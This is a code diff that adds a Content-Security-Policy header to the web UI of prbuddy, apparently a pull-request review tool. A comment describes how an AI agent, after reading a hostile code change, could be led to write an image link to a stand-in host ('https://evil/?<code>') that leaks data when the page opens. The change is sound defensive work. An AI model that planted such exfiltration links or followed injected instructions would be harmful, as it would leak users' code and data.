@@ -19,6 +19,23 @@ const missingPage = `<!doctype html><meta charset="utf-8"><title>prbuddy</title>
 <body style="font-family:system-ui;background:#0B0D12;color:#E6E8EE;display:grid;place-items:center;height:100vh;margin:0">
 <p>The web UI isn't built. Run <code>bun run build</code> in the prbuddy repo.</p></body>`;
 
+/**
+ * The page talks to this server only. An agent that read a hostile change could write `![](https://evil/?<code>)`
+ * into the brief, and the browser would send it just by opening the page. GitHub is allowed for avatars and the
+ * images in its comments.
+ */
+const CSP = [
+  "default-src 'none'",
+  "script-src 'unsafe-inline'", // the UI is one file with its script inside
+  "style-src 'unsafe-inline'",
+  'font-src data:',
+  "img-src 'self' data: https://github.com https://*.githubusercontent.com",
+  "connect-src 'self'",
+  "base-uri 'none'",
+  "form-action 'none'",
+  "frame-ancestors 'none'",
+].join('; ');
+
 function errorBody(err: unknown) {
   if (err instanceof PrbuddyError) return { status: err.status, error: { code: err.code, message: err.message } };
   return { status: 500, error: { code: 'internal', message: err instanceof Error ? err.message : String(err) } };
@@ -62,7 +79,7 @@ export function createApp({ ctx, token, hosts, page = missingPage }: AppOptions)
 
   for (const command of commandList) if (command.http !== false) addRoute(app, command, ctx);
 
-  app.get('/', (c) => c.html(page));
+  app.get('/', (c) => c.html(page, 200, { 'content-security-policy': CSP }));
 
   app.onError((err, c) => {
     const { status, error } = errorBody(err);
